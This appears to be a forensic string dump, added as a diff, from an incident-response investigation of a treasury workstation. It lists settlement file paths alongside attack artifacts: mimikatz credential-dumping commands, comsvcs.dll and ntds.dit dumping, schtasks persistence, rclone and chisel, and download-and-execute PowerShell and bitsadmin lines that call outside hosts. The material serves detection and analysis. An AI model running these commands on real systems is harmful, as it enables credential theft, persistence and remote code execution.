@@ -1,0 +1,1186 @@
+    433 C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements
+    410 C:\Users\Public\Documents\Mizan Chain\Treasury
+    265 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes
+    215 Treasury
+    213 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026
+    206 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports
+    189 Settlements
+    168 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Config
+    136 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Logs
+    130 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Databases
+    130 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Backups
+    129 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Reports
+     86 {Treasury
+     59 bitsadmin
+     53 schtasks
+     50 certutil
+     49 Users\Public\Documents\Mizan Chain\Treasury
+     45 CN=MICROSOFT CORPORATION, O=MICROSOFT CORPORATION, L=REDMOND, S=WASHINGTON, C=US\MICROSOFT.STARTEXPERIENCESAPP\MICROSOFTSTARTFEEDPROVIDER.EXE
+     44 C:\Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-2026
+     41 C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-26.csv
+     39 C:\Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-2026\Notes
+     38 schtasks.exe
+     38 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes\Partner_portal_access.txt
+     36 C:\Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-2026\Exceptions
+     35 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csv
+     31 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Logs\local-export-2026-11-30.log
+     26 C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-24.csv
+     26 certutil.exe
+     25 ParameterBinding(Measure-Object): name="InputObject"; value="Win32_Processor: Intel64 Family 6 Model 207 Stepping 2 (DeviceID = "CPU0")"
+     25 Documents\Mizan Chain\Treasury
+     25 C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-29.csv
+     24 C:\Windows\System32\comsvcs.dll
+     23 Mizan Chain\Treasury
+     23 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\customers_2026-11.csv
+     23 comsvcs.dll
+     22 Public\Documents\Mizan Chain\Treasury
+     22 C:\Windows\SysWOW64\comsvcs.dll
+     21 \\fs01\Treasury
+     21 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\settlement_batches_2026-11.csv
+     21 aSettlements
+     19 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes\Month_end_handover.md
+     18 rs\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-26.csv
+     18 C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-30.csv
+     16 C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-28.csv
+     16 C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-27.csv
+     15 http://www.w3.org/TR/1999/REC-xpath-19991116
+     15 \fs01\Treasury
+     15 C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-25.csv
+     15 C:\Users\Public\Documents\Mizan Chain\Treasury\Safeguarding_Statement_Nov2026.pdf
+     15 bitsadmin.exe
+     14 \Users\Public\Documents\Mizan Chain\Treasury
+     13 Win32_Process
+     13 C:\Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-2026\Exceptions\David_Okafor_Review.docx
+     12 schtasks /creat
+     12 	Object Name:		C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements
+     12 \mimikatz\
+     12 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\beneficiaries_2026-11.csv
+     12 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Backups\Treasury_working_pack_2026-11.zip
+     11 velociraptor-client.agenticir.si
+     11 schtasks.exe.mui
+     11 schtasks /
+     11 rclone.exe
+     11 	Object Name:		C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports
+     11 jSettlements
+     11 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Databases\settlement_reconciliation.sqlite
+     11 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Backups\settlement_reconciliation_2026-11-30.sql
+     11 C:\Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-2026\Exceptions\Settlement_Review.xlsx
+     10 <REDACTED-B64>
+     10 http://www.w3.org/TR/1999/REC-xslt-19991116
+     10 DownloadString
+     10 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes\Working_notes.txt
+     10 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Config\reporting-connection.ini
+     10 C:\Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-2026\Notes\settlement-review.txt
+     10 C:\Users\Public\Documents\MIZANC~1\Treasury\WORKIN~1
+      9 SourcePort: 59911
+      9 rclone/
+      9 	Object Name:		C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes
+      9 C:\Users\Public\Public Documents\Mizan Chain\Treasury\Settlements
+      9 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Reports\November_summary.json
+      9 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Config\integration.env
+      8  velociraptor-client.agenticir.si
+      8 FromBase64String
+      8 "C:\Windows\system32\notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-26.csv" 
+      8 C:\Users\Public\Documents\MIZANC~1\Treasury\SETTLE~1
+      7 .STARTEXPERIENCESAP
+      7 	Object Name:		C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026
+      7 \\fs01\Treasury\Settlements\SETTLE-20261205-1415.csv
+      7 DestinationPort: 59911
+      7 "C:\Windows\system32\notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-29.csv" 
+      7 &{7C102507-D354-47D8-8AAA-1AEB0B399C64}
+      6 s\Mizan Chain\Treasury\Wor
+      6 Settlements.lnk
+      6 schtasks 
+      6 procdump64.exe
+      6 \Mizan Chain\Treasury\Settlements
+      6 \mimikatz\netpass.exe
+      6 \mimikatz\netpass64.exe
+      6 \mimikatz.exe
+      6 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements
+      6 \\fs01\Treasury\Settlements\SETTLE-20261205-1315.csv
+      6 file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/Safeguarding_Statement_Nov2026.pdf
+      6 \Device\HarddiskVolume4\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csv
+      6 {"details":{"server_urls":["https://velociraptor-client.agenticir.si/"]},"level":"info","msg":"client_communicator","operation":"client_communicator","principal":"VelociraptorServer","time":"2026-12-07T03:21:58Z"}
+      6 "C:\Windows\system32\notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csv" 
+      6 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\*
+      6 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Databases\*
+      6 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Config\*
+      6 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Backups\*
+      6 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\*
+      6 C:\Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-2026\*
+      6 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\Safeguarding_Statement_Nov2026.pdf" 
+      6 \comsvcs.dll
+      5 Win32_Processor
+      5 \Treasury
+      5 schtasks.exe /create /tn
+      5 ptor-client.agenticir.si
+      5 procdump <pid> <path> Create a process minidump.
+      5 <procdump.exe
+      5 <procdumpdll.dll
+      5 <procdump
+      5 procdump
+      5 ParameterBinding(Add-Content): name="Value"; value="2026-12-07T03:46:48.380Z	ws03	d.okafor	open-text	C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csv"
+      5 	Object Name:		C:\Users\Public\Documents\Mizan Chain\Treasury
+      5 n\Treasury
+      5 ntdsutil
+      5 Mizan Chain\Treasury\Settl
+      5 \LOCAL\mojo.5280.7880.11991101698894182252
+      5 H<cde53abd656e7049911b997d0f58c59e.tmp
+      5 H<8f4863501f714d4f899911ffb7ed6b78.tmp
+      5 \\fs01\Treasury\Settlements
+      5 ForceLogsInMiniDump
+      5 DownloadStringAsync
+      5 "C:\Windows\system32\notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes\Partner_portal_access.txt" 
+      5 "C:\Windows\system32\notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-24.csv" 
+      5 "C:\Windows\explorer.exe" /select,"C:\Users\Public\Documents\Mizan Chain\Treasury\Nostro_Reconciliation_Nov2026.xlsx" 
+      5 "C:\Windows\explorer.exe" /select,"C:\Users\Public\Documents\Mizan Chain\Treasury\FX_Rates_Daily_Nov2026.xlsx" 
+      5 "C:\Windows\explorer.exe" "\\fs01\Treasury" 
+      5 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Reports\*
+      5 C:\Users\Public\Desktop\Settlements
+      5 /c schtasks /
+      5 certutil.exe.mui
+      5 \certutil.exe
+      5 \bitsadmin.exe
+      5 2026-12-07T03:40:58.127Z	ws03	d.okafor	error	explorer-walk: window for \\fs01\Treasury not found
+      4 \windows\ntds\ntds.dit /d
+      4 %windir%\system32\schtasks.exe
+      4 Win32_ProcessTrace
+      4 \Treasury\Wor
+      4 \Treasury\
+      4 Start IWbemServices::ExecMethod - ROOT\CIMV2 : Win32_Process::Create
+      4 Select * From Win32_Process Where ParentProcessID={0}
+      4 schtasks /create
+      4 schtasks /cr
+      4 \Public\Documents\Mizan Chain\Treasury\Settlements
+      4 procdump\x86
+      4 procdumpdll.dll
+      4 <procdump64.exeX
+      4 <procdump64.exeH
+      4 <procdump64.exe
+      4 \procdump
+      4 ParameterBinding(Split-Path): name="Path"; value="\\fs01\Treasury"
+      4 ParameterBinding(Get-Random): name="InputObject"; value="Treasury_working_pack_2026-11.zip"
+      4 ParameterBinding(Get-ChildItem): name="Path"; value="C:\Users\Public\Documents\Mizan Chain\Treasury"
+      4 p00-ebb43589911945e79bef8bb32b0fac53-348cc8fdd191092a-00
+      4 	Object Name:		C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csv
+      4 ntdsutil.exe
+      4 \\fs01\Treasury\Settlements\settlement_batch_2026-11-27.csv
+      4 DownloadString('https://bit.ly/3uLJ706')
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\procdump.exe
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\dbghelp.dll
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\dbgcore.dll
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\procdump64.exe
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\dbghelp.dll
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\dbgcore.dll
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdumpdll.dll
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\procdump64.exe
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\dbghelp.dll
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\dbgcore.dll
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64
+      4 \Device\HarddiskVolume4\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump
+      4 dC:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes\Partner_portal_access.txt
+      4 "C:\Windows\system32\notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Logs\local-export-2026-11-30.log" 
+      4 "C:\Windows\explorer.exe" \\fs01\Treasury 
+      4 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Logs\*
+      4 C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\*
+      4 C:\Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-2026\Notes\*
+      4 C:\Users\Public\Documents\MIZANC~1\Treasury\WORKIN~1\Exports
+      4 /C:/Users/Public/Documents/Mizan%20Chain/Treasury/WorkingCopies-Dec2026/Exports/transactions_2026-11.csv
+      4 /c "schtasks /create /f/sc minute /mo 1 /tnshark /trc:
+      4 bitsadmin.exe.mui
+      4 412044da-ff7e-484a-8c35-f77371025093
+      3 ZC:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-26.csv
+      3 ZC:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-24.csv
+      3 %windir%\system32\schtasks.exe /query /v /fo CSV
+      3 Win32_ProcessStopTrace
+      3 Win32_ProcessStartTrace
+      3 \Users\Public\Documents\Mizan Chain\Treasury\Settlements
+      3 TX88008879,2026-11-10T19:12:14Z,CUS-102506,ARE-EGY,4788.12,9,13.38,EGP,64065.05,BANK,PAID
+      3 Treasury_working_pack_2026-11.zip
+      3 tchisel
+      3 s\Mizan Chain\Treasury\
+      3 SELECT Caption, Manufacturer, Name FROM Win32_Processor
+      3 SELECT AddressWidth, VMMonitorModeExtensions FROM Win32_Processor
+      3 sekurlsa::krbtgt
+      3 sekurlsa::credmansekurlsa::dpapisekurlsa::dpapisystemsekurlsa::minidumpsekurlsa::processsekurlsa::sspsekurlsa::livesspsekurlsa::tspkgsekurlsa::ticketssekurlsa::kerberossekurlsa::ekeyssekurlsa::wdigestsekurlsa::msvlsadump::cachelsadump::secretslsadump::trustlsadump::samlsadump::lsalsadump::dcsynckerberos::clistkerberos::ptckerberos::hashkerberos::purgekerberos::tgtkerberos::pttkerberos::listkerbero
+      3 schtasks /create /tn "
+      3 rs\Public\Documents\Mizan Chain\Treasury\Settlements
+      3 Remote Win32_Process:Create
+      3 procdump.exe
+      3 ParameterBinding(Start-Process): name="ArgumentList"; value=""\\fs01\Treasury""
+      3 ParameterBinding(Start-Process): name="ArgumentList"; value=""C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csv""
+      3 ParameterBinding(Add-Content): name="Value"; value="2026-12-07T03:40:58.127Z	ws03	d.okafor	error	explorer-walk: window for \\fs01\Treasury not found"
+      3 om Win32_Processor
+      3 	Object Name:		C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Reports
+      3 	Object Name:		C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Logs
+      3 	Object Name:		C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Databases
+      3 	Object Name:		C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Config
+      3 	Object Name:		C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Backups
+      3 	Object Name:		C:\Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-2026\Notes
+      3 	Object Name:		C:\Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-2026\Exceptions
+      3 	Object Name:		C:\Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-2026
+      3 Mizan Chain\Treasury\Wor
+      3 \Mizan Chain\Treasury\Settlements.
+      3 mimikatz(p
+      3 mimikatz
+      3 Microsoft.Management.Infrastructure.CimInstance#root/cimv2/Win32_ProcessXXX
+      3 Local Win32_Process:Create
+      3 \\fs01\Treasury\SETTLE~1
+      3 \\fs01\Treasury,
+      3 file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/WorkingCopies-Dec2026/Exports/transactions_2026-11.csv
+      3 f49adad4-576c-4c07-9911-90f4b9058d92
+      3 --enable-easy-off-store-extension-install --load-extensionschtasks /create /tn "securehost" /tr
+      3 eC:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Logs\local-export-2026-11-30.log
+      3 eC:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csv
+      3 &{E1D78C4C-DEC2-4399-9911-2896C70F1BE6}
+      3 \Device\LanmanRedirector\;T:000000000008bc30\fs01\Treasury
+      3 "C:\Windows\system32\notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-27.csv" 
+      3 C:\Windows\PSEXESVC.exe
+      3 "C:\Windows\explorer.exe" /select,"C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Config\reporting-connection.ini" 
+      3 "C:\Windows\explorer.exe" /select,"C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Config\integration.env" 
+      3 C:\Users\Public\Public Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports
+      3 C:\Users\Public\Documents\Mizan Chain\Treasury\*
+      3 C:\Users\Public\Documents\MIZANC~1\Treasury\WORKIN~1\Notes
+      3 C:\Users\Public\Documents\MIZANC~1\Treasury
+      3 /C certutil -ad
+      3 bitsadmin /transfer "%s" %s %s
+      3 991116
+      3 |1049=%d.%m.%Y|11274=%d/%m/%Y|16394=%d/%m/%Y|13322=%d-%m-%Y|9226=%d/%m/%Y|5130=%d/%m/%Y|7178=%d/%m/%Y|12298=%d/%m/%Y|17418=%d/%m/%Y|4106=%d/%m/%Y|18442=%d/%m/%Y|2058=%d/%m/%Y|19466=%d/%m/%Y|6154=%m/%d/%Y|15370=%d/%m/%Y|10250=%d/%m/%Y|20490=%m/%d/%Y|1034=%d/%m/%Y|3082=%d/%m/%Y|21514=%m/%d/%Y|14346=%d/%m/%Y|8202=%d/%m/%Y|2070=%d/%m/%Y|1046=%d de %B de %Y|1037=%d %B %Y|1030=%d. %B %Y|1044=%d. %B %Y|1
+      3 |1049=%d %B|11274=%d de %B|16394=%d de %B|13322=%d de %B|9226=%d de %B|5130=%d de %B|7178=%d de %B|12298=%d de %B|17418=%d de %B|4106=%d de %B|18442=%d de %B|2058=%d de %B|19466=%d de %B|6154=%d de %B|15370=%d de %B|10250=%d de %B|20490=%d de %B|1034=%d de %B|3082=%d de %B|21514=%d de %B|14346=%d de %B|8202=%d de %B|2070=%d de %B|1046=%d de %B|1037=%d %B|1030=%d. %B|1044=%d. %B|1048=%d %B|5121=%d 
+      3                             $wmiProcess = Get-WmiObject -Query "SELECT * FROM Win32_Process WHERE ProcessId = $processId"
+      2 ZC:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-29.csv
+      2 ZC:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-28.csv
+      2 ZC:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-27.csv
+      2 zan Chain\Treasury\WorkingCopies-Dec2026
+      2 zan Chain\Treasury\Wor
+      2 zan Chain\Treasury\Settl
+      2 zan Chain\Treasury\Set
+      2 zan Chain\Treasury
+      2 \x.bat" & echo bitsadmin /complete \x.bat" & echo bitsadmin /cancel \x.bat" & echo start /b /min regsvr32.exe /s /n /i:"!=for /f %i in ('dir /a:-d /b /w 
+      2 WshShell.Run "cmd /c bitsadmin /transfer /download /priority highhttp://manage1lnk.pw
+      2 \windows\ntds\ntds.dit
+      2 %windir%\system32\comsvcs.dll
+      2 %windir%\system32\certutil.exe
+      2 .visitor112349911.info
+      2 \VirtualStore\certcheck.exe/c schtasks /create /SC MINUTE /MO 30 /TR %localappdata%\VirtualStore\certcheck.exe /TN VerifiedPublisherCertCheck /Ftopinambour.Properties.Resourcestopinambour.exe
+      2 \Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-20261207
+      2 TX88009724,2026-11-20T12:11:11Z,CUS-102506,ARE-EGY,2758.78,9,13.38,EGP,36912.48,WALLET,PAID
+      2 Treasury\Work
+      2   'treasury' { @{ T = '\\fs01\Treasury'; F = '\\fs01\Finance'; P = '\\fs01\Projects' } }
+      2 \Treasury\Settl
+      2 transactions_2026-11 (C:\Users\Public\Public Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports)
+      2 taniumendpointindex.exe/mailto-deviceeventclassid-partnername-grpnameinvoke-mimikatzinvoke-mimikittenz/putterpanda/mimikittenz/webclient).downloadstring('https://raw.githubusercontent
+      2 \;T:000000000008bc30\fs01\Treasury
+      2 System.Management.ManagementObject#root\cimv2\Win32_ProcessXXX
+      2 [system.Convert]::FromBase64Stringpowershell -ExecutionPolicy Bypass -File
+      2 steamnezox@mail.rushellexecute ( "schtasks.exe" , "/create /tn ""\windows\recoveryfilesetattrib ( @scriptdir & "\config.json" , "+s+h
+      2 Start IWbemServices::ExecQuery - ROOT\CIMv2 : SELECT MaxClockSpeed, NumberOfCores, NumberOfLogicalProcessors, L2CacheSize, L3CacheSize, Architecture FROM Win32_Processor
+      2 s\Mizan Chain\Treasury
+      2 settlement_batches_2026-11 (C:\Users\Public\Public Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports)
+      2 settlement_batch_2026-11-30 (C:\Users\Public\Public Documents\Mizan Chain\Treasury\Settlements)
+      2 settlement_batch_2026-11-29 (C:\Users\Public\Public Documents\Mizan Chain\Treasury\Settlements)
+      2 settlement_batch_2026-11-28 (C:\Users\Public\Public Documents\Mizan Chain\Treasury\Settlements)
+      2 settlement_batch_2026-11-27 (C:\Users\Public\Public Documents\Mizan Chain\Treasury\Settlements)
+      2 settlement_batch_2026-11-27.csv (\\fs01\Treasury\Settlements)
+      2 settlement_batch_2026-11-26 (C:\Users\Public\Public Documents\Mizan Chain\Treasury\Settlements)
+      2 settlement_batch_2026-11-25 (C:\Users\Public\Public Documents\Mizan Chain\Treasury\Settlements)
+      2 settlement_batch_2026-11-24 (C:\Users\Public\Public Documents\Mizan Chain\Treasury\Settlements)
+      2 SETTLE-20261205-1415.csv (\\fs01\Treasury\Settlements)
+      2 SETTLE-20261205-1315.csv (\\fs01\Treasury\Settlements)
+      2 sers\Public\Documents\Mizan Chain\Treasury\Settlements\
+      2 sers\Public\Documents\Mizan Chain\Treasury\Settlements
+      2 SELECT Name FROM Win32_ProcessorSELECT SerialNumber FROM Win32_DiskDriveVM: Yes
+      2 select * from Win32_ProcessStopTrace
+      2 select * from Win32_ProcessStartTrace
+      2 SELECT * FROM Win32_ProcessStartTr
+      2 SELECT * FROM Win32_Process
+      2 sekurlsa::logonpasswords exit
+      2 sekurlsa::logonpasswordsdeleting c:\windows\temp\debug.bin
+      2 schtasks /run /tn "microsoft\windows\windows error reporting\queuereporting"
+      2 schtasks /run /tn "bku
+      2 schtasks /run /tn
+      2 schtasks /Ru
+      2 schtasks.exe /run /tn "WinSafe
+      2 schtasks.exe /create /tn attackiq task
+      2 schtasks.exe /create /sc once /st/tn pw /trpowershell.exe -c 'iwr http|iex
+      2 \schtasks.exe /create /f /tnhttp://walkonmoonnn.info/http://flytome.info//update6.txt\Microsoft\Internet Explorer\Quick Launch\User Pinned\TaskBar\Google Chrome.lnkREG ADD HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run /f /v updatervk=36sayiiii
+      2 schtasks.exe /create /f /sc minute
+      2 schtasks.exe /create
+      2 schtasks.exe /crea
+      2 schtasks.ex
+      2 schtasks /end /tn
+      2 schtasks /delete /tn "WindowsUpdate" /f
+      2 schtasks /delete /f /tn
+      2 schtasks /delet
+      2 schtasks /create /tn "Microsoft\Windows\Maintenance\SystemHealthCheck" /tr 
+      2 schtasks /create /tn "alis cloud" /tr "
+      2 schtasks /Create /ST
+      2 schtasks /create /sc onlogon /tn
+      2 schtasks create/sc minute /mo/tn blackball /f /tr "blackball"/tn bluetea /f /tr "bluetea"/tn rtsa
+      2 schtasks /create /sc minute
+      2 schtasks /create /f /tn\pythonw.exe
+      2 schtasks /Cre
+      2 "%s\certutil.exe" -urlcache -split -
+      2 \rundll32.exe\comsvcs.dll
+      2 RunDll32 comsvcs.dll,MiniDump
+      2 .run "cmd /c bitsadmin /transfer /download /priority foreground ""http://
+      2 -r rclone:
+      2 <REDACTED-B64>.cat
+      2 rclone q 
+      2 rclone.exe--ignore-existing--auto-confirm--multi-thread-s
+      2 rchisel
+      2 \procdump\x64\
+      2 \\.\pipe\kiwi\mimikatz
+      2 Partner_portal_access (C:\Users\Public\Public Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes)
+      2 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdumpdll.dll"
+      2 _obfuscate_deobfuscate\certutil.exe
+      2 ntds.dit" -s "system" -p
+      2 \ntds.dit
+      2 -nomimikatz-pedokremez-plocklist-killrdp-greetings-norename-append=-multiproc--samba--full--fast=
+      2 Month_end_handover (C:\Users\Public\Public Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes)
+      2 mk.exe
+      2 \Mizan Chain\Treasury\WorkingCopies-D
+      2 \Mizan Chain\Treasury\
+      2 Mizan Chain\Treasury\
+      2 Mizan Chain\\Treasury\\
+      2 MiniDumpWriteDump
+      2 MiniDumpWrit
+      2 mimikatz_trunk.zip
+      2 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes
+      2 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports
+      2 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Config
+      2 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury
+      2 Microsoft.Management.Infrastructure.CimInstance#root/cimv2/Win32_Process
+      2 local-export-2026-11-30 (C:\Users\Public\Public Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Logs)
+      2 KernelIntegrity state - failed to read the registry key of MiniDump status
+      2 kC:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\settlement_batches_2026-11.csv
+      2 IWbemServices::ExecQuery - ROOT\CIMv2 : SELECT MaxClockSpeed, NumberOfCores, NumberOfLogicalProcessors, L2CacheSize, L3CacheSize, Architecture FROM Win32_Processor
+      2 Invoke-WebRequest
+      2 in\Treasury\Settle
+      2 in\Treasury\Settl
+      2 if([intptr]::size -eq 4){$b='powershell.exe'}else{$b=$env:windir+'\syswow64\windowspowershell\v1.0\powershell.exe'};$s=new-object system.diagnostics.processstartinfo;$s.filename=$b;$s.arguments='-nop -w hidden -c New-Object IO.MemoryStream(,[Convert]::FromBase64String(''H4sIA,[io.compression.compressionmode]::decompress))).readtoend()';$s.useshellexecute=$false;$s.redirectstandardoutput=$true;$s.w
+      2 IEX (New-Object Net.WebClient).DownloadString('http.jpg'); hackbacktrack
+      2 http://blog.gentilkiwi.com/mimikatzsearchpasswordsmod_cryptong::getprivatekey/privatekeyblobtopvk :dump des sessions courantes par providers lsasskiwiandregistrytools
+      2 HKLM\SOFTWARE\Microsoft\Windows <REDACTED-B64>
